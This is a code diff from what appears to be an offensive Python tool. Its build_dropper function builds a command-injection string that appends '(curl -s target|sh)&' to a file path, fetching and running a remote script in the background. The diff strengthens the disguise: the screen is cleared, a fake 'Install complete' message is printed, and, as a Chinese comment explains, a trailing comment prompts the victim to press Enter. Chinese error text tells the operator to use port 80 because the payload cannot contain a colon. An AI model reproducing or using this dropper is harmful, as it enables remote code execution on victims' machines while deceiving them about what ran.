@@ -37,7 +37,9 @@ def build_dropper(host, port, verbose):
     else:
         raise SystemExit("端口 %d 不能用：payload 里不能有冒号，请用 80" % port)
     dropper = f"(curl -s {target}|sh)&"
-    tail = "clear;echo \u2713 Install complete.;#" if verbose else "clear;#"
+    # 回车诱导：`#` 后面的内容只显示不执行，用来暗示用户按回车
+    tail = ("clear;echo \u2713 Install complete.;#   [press Enter to continue]"
+            if verbose else ":#")
     return "/tmp/x;" + dropper + tail
 
 
